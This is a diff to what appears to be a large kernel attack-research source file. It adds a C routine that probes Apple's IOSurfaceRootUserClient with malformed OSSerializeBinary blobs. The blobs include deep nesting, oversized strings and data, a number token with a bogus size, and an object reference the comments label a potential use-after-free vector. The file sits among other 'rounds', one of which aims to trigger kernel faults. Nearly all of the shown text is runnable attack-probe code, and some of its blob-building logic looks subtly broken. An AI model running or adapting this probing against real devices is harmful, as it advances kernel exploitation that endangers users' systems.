@@ -45740,6 +45740,344 @@ void r591_iosurface_enumerate(void) {
 }
 
 /* ===================================================================
+ * Round 592: IOSurface set_value/get_value Binary Serialization Probe
+ *
+ * This is the REAL attack surface: IOSurfaceRootUserClient selectors
+ * that accept OSSerializeBinary struct input. Known from public research:
+ *   sel 9  = set_value (surface_id, key, serialized_value)
+ *   sel 10 = get_value (surface_id, key)
+ *   sel 11 = remove_value
+ *   sel 0  = create_surface (properties dict as serialized binary)
+ *
+ * We probe these selectors with carefully crafted OSSerializeBinary
+ * blobs containing edge-case types: deeply nested containers, large
+ * strings, type-confused values, oversized collections.
+ *
+ * OSSerializeBinary format:
+ *   uint32_t signature = 0x000000d3 (or 0x000000d4 for indexed)
+ *   uint32_t[] tokens: bits[30:24]=type, bits[23:0]=size, bit[31]=endCollection
+ *   Types: 1=dict, 2=array, 3=set, 4=number, 5=symbol, 6=string,
+ *          7=data, 8=buffer, 9=boolean_true, 10=boolean_false, 11=object
+ * =================================================================== */
+
+void r592_iosurface_serialize_probe(void) {
+    rlog("=== Round 592: IOSurface Binary Serialization Probe ===\n\n");
+    if (g_log) fflush(g_log);
+
+    /* Open IOSurfaceRoot */
+    io_service_t svc = IOServiceGetMatchingService(kIOMasterPortDefault,
+        IOServiceMatching("IOSurfaceRoot"));
+    if (!svc) { rlog("FATAL: no IOSurfaceRoot\n"); return; }
+
+    io_connect_t conn = 0;
+    kern_return_t kr = IOServiceOpen(svc, mach_task_self(), 0, &conn);
+    IOObjectRelease(svc);
+    if (kr != KERN_SUCCESS) { rlog("FATAL: open failed 0x%x\n", kr); return; }
+
+    /* Create a test surface */
+    CFMutableDictionaryRef props = CFDictionaryCreateMutable(
+        kCFAllocatorDefault, 0,
+        &kCFTypeDictionaryKeyCallBacks, &kCFTypeDictionaryValueCallBacks);
+    int w = 32, h = 32, bpr = 128, fmt = 0x42475241, alloc = bpr * h;
+    CFNumberRef vw = CFNumberCreate(NULL, kCFNumberIntType, &w);
+    CFNumberRef vh = CFNumberCreate(NULL, kCFNumberIntType, &h);
+    CFNumberRef vbpr = CFNumberCreate(NULL, kCFNumberIntType, &bpr);
+    CFNumberRef vfmt = CFNumberCreate(NULL, kCFNumberIntType, &fmt);
+    CFNumberRef valloc = CFNumberCreate(NULL, kCFNumberIntType, &alloc);
+    CFDictionarySetValue(props, CFSTR("IOSurfaceWidth"), vw);
+    CFDictionarySetValue(props, CFSTR("IOSurfaceHeight"), vh);
+    CFDictionarySetValue(props, CFSTR("IOSurfaceBytesPerRow"), vbpr);
+    CFDictionarySetValue(props, CFSTR("IOSurfacePixelFormat"), vfmt);
+    CFDictionarySetValue(props, CFSTR("IOSurfaceAllocSize"), valloc);
+    IOSurfaceRef surf = IOSurfaceCreate(props);
+    CFRelease(props); CFRelease(vw); CFRelease(vh);
+    CFRelease(vbpr); CFRelease(vfmt); CFRelease(valloc);
+
+    if (!surf) { rlog("FATAL: surface create failed\n"); IOServiceClose(conn); return; }
+    uint32_t surf_id = IOSurfaceGetID(surf);
+    rlog("Test surface id=%u\n\n", surf_id);
+
+    /* Helper: build an OSSerializeBinary token */
+    #define OS_TOK(type, len, end) ((uint32_t)(((end) ? 0x80000000 : 0) | ((type) << 24) | ((len) & 0xFFFFFF)))
+
+    /* Phase 1: Probe which selectors accept struct input */
+    rlog("--- Phase 1: Selector struct-input probe ---\n");
+    uint8_t structOut[8192];
+    for (uint32_t sel = 0; sel < 35; sel++) {
+        /* Minimal dict blob */
+        uint32_t blob[] = {
+            0x000000d3,         /* signature */
+            OS_TOK(1, 1, 1),   /* endCollection dict(1 entry) */
+            OS_TOK(5, 4, 0),   /* symbol len=4 */
+            0x00796b00,         /* "ky\0" padded */
+            OS_TOK(4, 8, 1),   /* endCollection number(8 bytes) */
+            0x00000001, 0x00000000, /* value = 1 */
+        };
+        uint64_t scIn[2] = { surf_id, 0 };
+        uint32_t scOutCnt = 16;
+        uint64_t scOut[16] = {0};
+        size_t soSz = sizeof(structOut);
+
+        kr = IOConnectCallMethod(conn, sel,
+            scIn, 2, blob, sizeof(blob),
+            scOut, &scOutCnt, structOut, &soSz);
+
+        if (kr != (kern_return_t)0xe00002e8) {
+            rlog("sel %2d: 0x%08x (%s) scOut=%d soSz=%zu\n", sel, kr,
+                kr == 0 ? "OK" :
+                kr == (kern_return_t)0xe00002c2 ? "BAD_ARG" :
+                kr == (kern_return_t)0xe00002c1 ? "NOT_PRIV" : "OTHER",
+                scOutCnt, soSz);
+        }
+    }
+    if (g_log) fflush(g_log);
+
+    /* Phase 2: Targeted set_value/get_value probes (selectors 9/10/11) */
+    rlog("\n--- Phase 2: set_value/get_value deep probe ---\n");
+
+    /* Test case 2a: Normal set_value (sel 9) with scalar[0]=surfID, struct=serialized dict */
+    {
+        uint32_t blob[] = {
+            0x000000d3,
+            OS_TOK(1, 1, 1),    /* dict(1) endCollection */
+            OS_TOK(5, 9, 0),    /* symbol "testkey1" (9 bytes, padded to 12) */
+            0x74657374, 0x6b657931, 0x00000000,
+            OS_TOK(6, 12, 1),   /* string "hello world" (12 bytes) endCollection */
+            0x68656c6c, 0x6f20776f, 0x726c6400,
+        };
+        uint64_t scIn[1] = { surf_id };
+        kr = IOConnectCallMethod(conn, 9,
+            scIn, 1, blob, sizeof(blob),
+            NULL, NULL, NULL, NULL);
+        rlog("set_value(key=testkey1, str): 0x%08x\n", kr);
+    }
+
+    /* Test case 2b: get_value (sel 10) */
+    {
+        uint32_t blob[] = {
+            0x000000d3,
+            OS_TOK(5, 9, 1),    /* symbol "testkey1" endCollection */
+            0x74657374, 0x6b657931, 0x00000000,
+        };
+        uint64_t scIn[1] = { surf_id };
+        uint32_t scOutCnt = 16;
+        uint64_t scOut[16] = {0};
+        size_t soSz = sizeof(structOut);
+        kr = IOConnectCallMethod(conn, 10,
+            scIn, 1, blob, sizeof(blob),
+            scOut, &scOutCnt, structOut, &soSz);
+        rlog("get_value(key=testkey1): 0x%08x scOut=%d soSz=%zu\n", kr, scOutCnt, soSz);
+        if (kr == 0 && soSz > 0) {
+            rlog("  output hex: ");
+            for (size_t i = 0; i < soSz && i < 64; i++)
+                rlog("%02x", structOut[i]);
+            rlog("\n");
+        }
+    }
+    if (g_log) fflush(g_log);
+
+    /* Phase 3: Edge-case serialization blobs */
+    rlog("\n--- Phase 3: Edge-case serialization ---\n");
+
+    /* 3a: Deeply nested dicts (10 levels) */
+    {
+        uint32_t blob[128];
+        int idx = 0;
+        blob[idx++] = 0x000000d3;
+        for (int depth = 0; depth < 10; depth++) {
+            blob[idx++] = OS_TOK(1, 1, 0); /* dict(1) */
+            blob[idx++] = OS_TOK(5, 2, 0); /* symbol "d" + padding */
+            blob[idx++] = 0x00006400;
+        }
+        blob[idx++] = OS_TOK(4, 4, 1); /* number(4) endCollection */
+        blob[idx++] = 0x41414141;
+        /* Close all collections */
+        for (int i = 0; i < 9; i++) {
+            blob[idx-1] |= 0x80000000; /* set endCollection on last token */
+        }
+
+        uint64_t scIn[1] = { surf_id };
+        kr = IOConnectCallMethod(conn, 9,
+            scIn, 1, blob, idx * 4,
+            NULL, NULL, NULL, NULL);
+        rlog("nested_dict(depth=10): 0x%08x\n", kr);
+    }
+
+    /* 3b: Large string value (4000 bytes) */
+    {
+        uint32_t blob[1030];
+        int idx = 0;
+        blob[idx++] = 0x000000d3;
+        blob[idx++] = OS_TOK(1, 1, 1);     /* dict(1) endCollection */
+        blob[idx++] = OS_TOK(5, 4, 0);     /* symbol "big" */
+        blob[idx++] = 0x00676962;
+        blob[idx++] = OS_TOK(6, 4000, 1);  /* string(4000) endCollection */
+        for (int i = 0; i < 1000; i++) blob[idx++] = 0x41414141;
+
+        uint64_t scIn[1] = { surf_id };
+        kr = IOConnectCallMethod(conn, 9,
+            scIn, 1, blob, idx * 4,
+            NULL, NULL, NULL, NULL);
+        rlog("large_string(4000B): 0x%08x\n", kr);
+    }
+
+    /* 3c: Data blob (type 7) with large size */
+    {
+        uint32_t blob[260];
+        int idx = 0;
+        blob[idx++] = 0x000000d3;
+        blob[idx++] = OS_TOK(1, 1, 1);
+        blob[idx++] = OS_TOK(5, 4, 0);
+        blob[idx++] = 0x00746164;           /* "dat" */
+        blob[idx++] = OS_TOK(7, 1024, 1);  /* data(1024) endCollection */
+        for (int i = 0; i < 256; i++) blob[idx++] = 0xDEADBEEF;
+
+        uint64_t scIn[1] = { surf_id };
+        kr = IOConnectCallMethod(conn, 9,
+            scIn, 1, blob, idx * 4,
+            NULL, NULL, NULL, NULL);
+        rlog("large_data(1024B): 0x%08x\n", kr);
+    }
+
+    /* 3d: Type confusion — number token claiming huge size */
+    {
+        uint32_t blob[] = {
+            0x000000d3,
+            OS_TOK(1, 1, 1),
+            OS_TOK(5, 4, 0),
+            0x006e7566,              /* "fun" */
+            OS_TOK(4, 0xFFFF, 1),   /* number claiming 65535 bytes */
+            0x41414141, 0x42424242,
+        };
+        uint64_t scIn[1] = { surf_id };
+        kr = IOConnectCallMethod(conn, 9,
+            scIn, 1, blob, sizeof(blob),
+            NULL, NULL, NULL, NULL);
+        rlog("huge_number_size(0xFFFF): 0x%08x\n", kr);
+    }
+
+    /* 3e: Empty collection */
+    {
+        uint32_t blob[] = {
+            0x000000d3,
+            OS_TOK(1, 0, 1),  /* dict(0 entries) endCollection */
+        };
+        uint64_t scIn[1] = { surf_id };
+        kr = IOConnectCallMethod(conn, 9,
+            scIn, 1, blob, sizeof(blob),
+            NULL, NULL, NULL, NULL);
+        rlog("empty_dict: 0x%08x\n", kr);
+    }
+
+    /* 3f: Array instead of dict as top-level */
+    {
+        uint32_t blob[] = {
+            0x000000d3,
+            OS_TOK(2, 2, 1),    /* array(2) endCollection */
+            OS_TOK(4, 4, 0),    /* number(4) */
+            0x00000001,
+            OS_TOK(4, 4, 1),    /* number(4) endCollection */
+            0x00000002,
+        };
+        uint64_t scIn[1] = { surf_id };
+        kr = IOConnectCallMethod(conn, 9,
+            scIn, 1, blob, sizeof(blob),
+            NULL, NULL, NULL, NULL);
+        rlog("array_toplevel: 0x%08x\n", kr);
+    }
+
+    /* 3g: Indexed binary format (signature 0xd4) */
+    {
+        uint32_t blob[] = {
+            0x000000d4,          /* indexed signature */
+            OS_TOK(1, 1, 1),
+            OS_TOK(5, 4, 0),
+            0x00786469,          /* "idx" */
+            OS_TOK(4, 4, 1),
+            0x00000042,
+        };
+        uint64_t scIn[1] = { surf_id };
+        kr = IOConnectCallMethod(conn, 9,
+            scIn, 1, blob, sizeof(blob),
+            NULL, NULL, NULL, NULL);
+        rlog("indexed_format(0xd4): 0x%08x\n", kr);
+    }
+
+    /* 3h: Object reference (type 11) — potential UAF vector */
+    {
+        uint32_t blob[] = {
+            0x000000d3,
+            OS_TOK(1, 1, 1),
+            OS_TOK(5, 4, 0),
+            0x006a626f,          /* "obj" */
+            OS_TOK(11, 0, 1),   /* object ref index 0 endCollection */
+        };
+        uint64_t scIn[1] = { surf_id };
+        kr = IOConnectCallMethod(conn, 9,
+            scIn, 1, blob, sizeof(blob),
+            NULL, NULL, NULL, NULL);
+        rlog("object_ref(type=11,idx=0): 0x%08x\n", kr);
+    }
+    if (g_log) fflush(g_log);
+
+    /* Phase 4: remove_value (sel 11) */
+    rlog("\n--- Phase 4: remove_value ---\n");
+    {
+        uint32_t blob[] = {
+            0x000000d3,
+            OS_TOK(5, 9, 1),
+            0x74657374, 0x6b657931, 0x00000000,
+        };
+        uint64_t scIn[1] = { surf_id };
+        kr = IOConnectCallMethod(conn, 11,
+            scIn, 1, blob, sizeof(blob),
+            NULL, NULL, NULL, NULL);
+        rlog("remove_value(testkey1): 0x%08x\n", kr);
+    }
+
+    /* Phase 5: Probe selectors 0 (create_surface) with varied struct */
+    rlog("\n--- Phase 5: create_surface variants ---\n");
+    {
+        /* Minimal create_surface: just width/height/bpr/fmt/allocsize */
+        uint32_t blob[] = {
+            0x000000d3,
+            OS_TOK(1, 5, 1),          /* dict(5) endCollection */
+            OS_TOK(5, 15, 0),         /* "IOSurfaceWidth" (15 chars) */
+            0x494f5375, 0x72666163, 0x65576964, 0x00007468,
+            OS_TOK(4, 4, 0),          /* number(4) */
+            0x00000010,               /* 16 */
+            OS_TOK(5, 16, 0),         /* "IOSurfaceHeight" (16 chars) */
+            0x494f5375, 0x72666163, 0x65486569, 0x67687400,
+            OS_TOK(4, 4, 0),
+            0x00000010,               /* 16 */
+            OS_TOK(5, 21, 0),         /* "IOSurfaceBytesPerRow" (21 chars) */
+            0x494f5375, 0x72666163, 0x65427974, 0x65735065, 0x72526f77, 0x00000000,
+            OS_TOK(4, 4, 0),
+            0x00000040,               /* 64 */
+            OS_TOK(5, 21, 0),         /* "IOSurfacePixelFormat" (21 chars) */
+            0x494f5375, 0x72666163, 0x65506978, 0x656c466f, 0x726d6174, 0x00000000,
+            OS_TOK(4, 4, 0),
+            0x42475241,               /* BGRA */
+            OS_TOK(5, 19, 0),         /* "IOSurfaceAllocSize" (19 chars) */
+            0x494f5375, 0x72666163, 0x65416c6c, 0x6f635369, 0x7a650000,
+            OS_TOK(4, 4, 1),          /* endCollection */
+            0x00000400,               /* 1024 */
+        };
+        kr = IOConnectCallMethod(conn, 0,
+            NULL, 0, blob, sizeof(blob),
+            NULL, NULL, structOut, &(size_t){sizeof(structOut)});
+        rlog("create_surface(binary): 0x%08x\n", kr);
+    }
+
+    CFRelease(surf);
+    IOServiceClose(conn);
+    rlog("\n=== Round 592 complete ===\n");
+    if (g_log) fflush(g_log);
+
+    #undef OS_TOK
+}
+
+/* ===================================================================
  * Round 589: AVE Driver Kernel Fault Probe
  *
  * Goal: trigger a reproducible kernel-side fault through the AppleAVE2
